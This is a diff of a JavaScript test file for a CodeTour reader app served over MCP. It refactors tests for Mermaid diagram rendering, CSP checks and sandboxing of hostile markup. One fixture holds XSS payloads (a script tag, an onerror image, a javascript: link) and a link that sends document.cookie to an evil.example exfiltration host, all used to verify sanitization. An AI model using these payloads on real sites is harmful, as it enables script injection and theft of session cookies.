@@ -9,7 +9,10 @@
  * invalid identifiers and out-of-workspace access refused without mutating
  * the selection (ticket #460); sanitized rich HTML and images through the
  * shared ADR 0007 pipeline, hostile-markup filtering, the bundle's CSP with
- * its per-read script nonce, and unavailable-image degradation (ticket #466).
+ * its per-read script nonce, and unavailable-image degradation (ticket #466);
+ * Mermaid diagrams drawn as sanitized SVG through the shared renderer, the
+ * bundle's zoom/reset controls, invalid-syntax diagnostics and hostile-fence
+ * sandboxing (ticket #467).
  */
 import test from "node:test";
 import assert from "node:assert/strict";
@@ -436,38 +439,30 @@ test("an existing Mermaid diagram reaches the reader as a sanitized SVG image th
   // Tour is drawn by the one shared description renderer (ADR 0045 rasterized
   // mode — the bundle has no Mermaid runtime of its own) and travels through
   // the shared ADR 0007 pipeline. Observed at the MCP seam, not internals.
-  const root = mkdtempSync(path.join(os.tmpdir(), "codetour-mcp-app-mermaid-"));
-  let child;
-  let client;
-  try {
-    execFileSync("git", ["init", "-q", root]);
-    mkdirSync(path.join(root, ".tours"));
-    writeFileSync(path.join(root, ".tours", "diagram.tour"), JSON.stringify({
-      title: "Diagram fixture",
-      steps: [
-        {
-          title: "Diagram step",
-          description: [
-            "# Architecture",
-            "",
-            "Before the diagram.",
-            "",
-            "**Diagram — Flow**",
-            "```mermaid",
-            "flowchart TD",
-            "  A[Start] --> B[End]",
-            "```",
-            "",
-            "After the diagram."
-          ].join("\n"),
-          file: "src/first.ts",
-          line: 1
-        },
-        { title: "Plain step", description: "Second description", file: "src/second.ts", line: 2 }
-      ]
-    }));
-    ({ child, client } = await startServer(root));
-
+  await withMcpAppServer({ "diagram.tour": {
+    title: "Diagram fixture",
+    steps: [
+      {
+        title: "Diagram step",
+        description: [
+          "# Architecture",
+          "",
+          "Before the diagram.",
+          "",
+          "**Diagram — Flow**",
+          "```mermaid",
+          "flowchart TD",
+          "  A[Start] --> B[End]",
+          "```",
+          "",
+          "After the diagram."
+        ].join("\n"),
+        file: "src/first.ts",
+        line: 1
+      },
+      { title: "Plain step", description: "Second description", file: "src/second.ts", line: 2 }
+    ]
+  } }, async ({ client }) => {
     const opened = await client.callTool({ name: "show_codetour", arguments: {} });
     assert.notEqual(opened.isError, true);
     const step = opened.structuredContent?.step;
@@ -499,11 +494,7 @@ test("an existing Mermaid diagram reaches the reader as a sanitized SVG image th
     });
     assert.notEqual(back.isError, true);
     assert.match(back.structuredContent?.step?.descriptionHtml ?? "", /data:image\/svg\+xml;base64,/);
-  } finally {
-    await client?.close().catch(() => {});
-    child?.kill();
-    rmSync(root, { force: true, recursive: true });
-  }
+  });
 });
 
 test("the served bundle carries diagram zoom and reset controls under its existing CSP", { timeout: 20000 }, async () => {
@@ -513,18 +504,10 @@ test("the served bundle carries diagram zoom and reset controls under its existi
   // pointer drag on the diagram image itself. Observed on the served
   // resource, not through internals. The controls run inside the same
   // nonce'd module script, so the #466 CSP needs no new origin.
-  const root = mkdtempSync(path.join(os.tmpdir(), "codetour-mcp-app-controls-"));
-  let child;
-  let client;
-  try {
-    execFileSync("git", ["init", "-q", root]);
-    mkdirSync(path.join(root, ".tours"));
-    writeFileSync(path.join(root, ".tours", "plain.tour"), JSON.stringify({
-      title: "Plain fixture",
-      steps: [{ title: "Plain step", description: "Plain description", file: "src/a.ts", line: 1 }]
-    }));
-    ({ child, client } = await startServer(root));
-
+  await withMcpAppServer({ "plain.tour": {
+    title: "Plain fixture",
+    steps: [{ title: "Plain step", description: "Plain description", file: "src/a.ts", line: 1 }]
+  } }, async ({ client }) => {
     const resource = await client.readResource({ uri: "ui://codetour/reader" });
     const bundle = resource.contents[0]?.text ?? "";
     assert.match(bundle, /<template id="diagram-controls">/, "the bundle carries the diagram controls template");
@@ -538,11 +521,7 @@ test("the served bundle carries diagram zoom and reset controls under its existi
     assert.match(csp, /img-src data:/, "diagram images still load from data: URIs only");
     assert.doesNotMatch(csp, /img-src[^;]*https?:/i, "no external image origin was added");
     assert.doesNotMatch(csp, /script-src[^;]*'unsafe-inline'/, "scripts still require the per-read nonce");
-  } finally {
-    await client?.close().catch(() => {});
-    child?.kill();
-    rmSync(root, { force: true, recursive: true });
-  }
+  });
 });
 
 test("an invalid Mermaid syntax gives a readable diagnostic without blocking the description or navigation", { timeout: 20000 }, async () => {
@@ -550,38 +529,30 @@ test("an invalid Mermaid syntax gives a readable diagnostic without blocking the
   // parse is replaced by the shared renderer's compact warning, inline in the
   // description — the surrounding text and step navigation stay usable, and
   // no model call is involved (the reading path imports no agent client).
-  const root = mkdtempSync(path.join(os.tmpdir(), "codetour-mcp-app-broken-diagram-"));
-  let child;
-  let client;
-  try {
-    execFileSync("git", ["init", "-q", root]);
-    mkdirSync(path.join(root, ".tours"));
-    writeFileSync(path.join(root, ".tours", "broken.tour"), JSON.stringify({
-      title: "Broken diagram fixture",
-      steps: [
-        {
-          title: "Broken diagram step",
-          description: [
-            "# Readable heading",
-            "",
-            "Text before the broken diagram.",
-            "",
-            "**Diagram — Broken**",
-            "```mermaid",
-            "flowchart TD",
-            "  A[broken --> B[",
-            "```",
-            "",
-            "Text after the broken diagram."
-          ].join("\n"),
-          file: "src/first.ts",
-          line: 1
-        },
-        { title: "Plain step", description: "Second description", file: "src/second.ts", line: 2 }
-      ]
-    }));
-    ({ child, client } = await startServer(root));
-
+  await withMcpAppServer({ "broken.tour": {
+    title: "Broken diagram fixture",
+    steps: [
+      {
+        title: "Broken diagram step",
+        description: [
+          "# Readable heading",
+          "",
+          "Text before the broken diagram.",
+          "",
+          "**Diagram — Broken**",
+          "```mermaid",
+          "flowchart TD",
+          "  A[broken --> B[",
+          "```",
+          "",
+          "Text after the broken diagram."
+        ].join("\n"),
+        file: "src/first.ts",
+        line: 1
+      },
+      { title: "Plain step", description: "Second description", file: "src/second.ts", line: 2 }
+    ]
+  } }, async ({ client }) => {
     const opened = await client.callTool({ name: "show_codetour", arguments: {} });
     assert.notEqual(opened.isError, true, "the invalid diagram does not fail the reading");
     const step = opened.structuredContent?.step;
@@ -607,11 +578,7 @@ test("an invalid Mermaid syntax gives a readable diagnostic without blocking the
     assert.notEqual(back.isError, true);
     assert.equal(back.structuredContent?.selectedIndex, 0);
     assert.match(back.structuredContent?.step?.descriptionHtml ?? "", /could not be rendered/);
-  } finally {
-    await client?.close().catch(() => {});
-    child?.kill();
-    rmSync(root, { force: true, recursive: true });
-  }
+  });
 });
 
 test("a malicious Mermaid diagram is sandboxed: sanitized SVG, no external reference, no model call", { timeout: 20000 }, async () => {
@@ -623,38 +590,30 @@ test("a malicious Mermaid diagram is sandboxed: sanitized SVG, no external refer
   // discovery/rendering tools and imports no agent or model client, so no
   // model call is possible in this flow; the test exercises the complete
   // read-and-navigate flow with no agent configured.
-  const root = mkdtempSync(path.join(os.tmpdir(), "codetour-mcp-app-evil-diagram-"));
-  let child;
-  let client;
-  try {
-    execFileSync("git", ["init", "-q", root]);
-    mkdirSync(path.join(root, ".tours"));
-    writeFileSync(path.join(root, ".tours", "evil.tour"), JSON.stringify({
-      title: "Hostile diagram fixture",
-      steps: [
-        {
-          title: "Hostile diagram step",
-          description: [
-            "Text before the hostile diagram.",
-            "",
-            "**Diagram — Attack**",
-            "```mermaid",
-            "flowchart TD",
-            "  A[\"<script>alert(1)</script>\"] --> B[\"<img src=x onerror=alert(1)>\"]",
-            "  click A \"javascript:alert(1)\"",
-            "  click B \"https://evil.example/exfil?d=document.cookie\"",
-            "```",
-            "",
-            "Text after the hostile diagram."
-          ].join("\n"),
-          file: "src/first.ts",
-          line: 1
-        },
-        { title: "Plain step", description: "Second description", file: "src/second.ts", line: 2 }
-      ]
-    }));
-    ({ child, client } = await startServer(root));
-
+  await withMcpAppServer({ "evil.tour": {
+    title: "Hostile diagram fixture",
+    steps: [
+      {
+        title: "Hostile diagram step",
+        description: [
+          "Text before the hostile diagram.",
+          "",
+          "**Diagram — Attack**",
+          "```mermaid",
+          "flowchart TD",
+          "  A[\"<script>alert(1)</script>\"] --> B[\"<img src=x onerror=alert(1)>\"]",
+          "  click A \"javascript:alert(1)\"",
+          "  click B \"https://evil.example/exfil?d=document.cookie\"",
+          "```",
+          "",
+          "Text after the hostile diagram."
+        ].join("\n"),
+        file: "src/first.ts",
+        line: 1
+      },
+      { title: "Plain step", description: "Second description", file: "src/second.ts", line: 2 }
+    ]
+  } }, async ({ client }) => {
     const opened = await client.callTool({ name: "show_codetour", arguments: {} });
     assert.notEqual(opened.isError, true, "the hostile diagram does not fail the reading");
     const html = opened.structuredContent?.step?.descriptionHtml ?? "";
@@ -700,11 +659,7 @@ test("a malicious Mermaid diagram is sandboxed: sanitized SVG, no external refer
     assert.doesNotMatch(csp, /img-src[^;]*https?:/i);
     assert.doesNotMatch(bundle, /<script[^>]+src="https?:/i, "no external script");
     assert.doesNotMatch(bundle, /<link[^>]+href="https?:/i, "no external stylesheet");
-  } finally {
-    await client?.close().catch(() => {});
-    child?.kill();
-    rmSync(root, { force: true, recursive: true });
-  }
+  });
 });
 
 test("an unavailable image leaves the text and navigation usable without a model call", { timeout: 20000 }, async () => {
